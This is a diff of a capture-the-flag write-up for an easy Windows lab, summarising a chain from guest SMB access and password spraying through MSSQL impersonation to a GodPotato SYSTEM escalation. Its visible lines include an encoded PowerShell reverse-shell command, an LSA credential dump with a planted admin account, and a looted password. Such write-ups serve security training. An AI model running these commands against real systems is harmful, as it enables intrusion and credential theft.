@@ -2,17 +2,14 @@
 
 
 # Overview 
----
 - **Difficulty**: Easy
 - **Platform**: Windows
 - **Link**: https://www.hacksmarter.org/courses/1b2c3202-4d4f-4d4d-98ec-f7dd9c873c52
 
 ## Resolution Summary 
----
 Using Guest access to the HR SMB share, we retrieved a list of names as well as a default password for new accounts. Upon spraying the password to a generated list of usernames, we gained access as `tim.torner` to the IT share, which hosted a password-protected KDB file which we cracked open, allowing us to retrieve credentials for `fred.green` and gain a WinRM access on the target. Noticing a local MSSQL instance running, we exposed it using Ligolo-ng and authenticated to it. Finding out we could impersonate the `sa` user and executed OS commands, we gained a reverse shell as `sysadmin`, which had `SeImpersonatePrivilege` enabled. Finally, we used the `GodPotato` exploit to abuse `SeImpersonatePrivilege` and gained a SYSTEM reverse shell. 
 
 # Walkthrough 
----
 - First of all, we ran an Nmap scan in order to reveal available services. We noticed that SMB was running: 
 ```bash
 sudo nmap 10.1.7.80 -p- -vv
@@ -250,7 +247,6 @@ C:\Windows\Temp\GodPotato.exe -cmd "powershell -e JABjAGwAaQBlAG4AdAAgAD0AIABOAG
 - From there, retrieving the `sysadmin` password can be done by dumping LSA using tools such as Mimikatz.
 
 # Extra Mile 
----
 - In this lab we tried at some point, using our SYSTEM command execution primitive with `GodPotato`, to create a new user and add him to the local administrators' group.
 - This could be done with, which was what we used at first: 
 ```bash
@@ -301,11 +297,9 @@ nxc smb 10.1.7.80 -u hacker -p 'P@ssword123' --lsa
 
 
 # Trophy 
----
 **sysadmin password → `RRxcgEJSpZPnQAR90`**
 
 # Lessons Learned
----
 - When gaining an MSSQL session via `mssqlclient`, use the built-in commands for enumeration too instead of solely relying on SQL queries.
 
 - Instead of using the GodPotato exploit directly within the MSSQL session, gain a stable shell on the target first, then run the exploit.
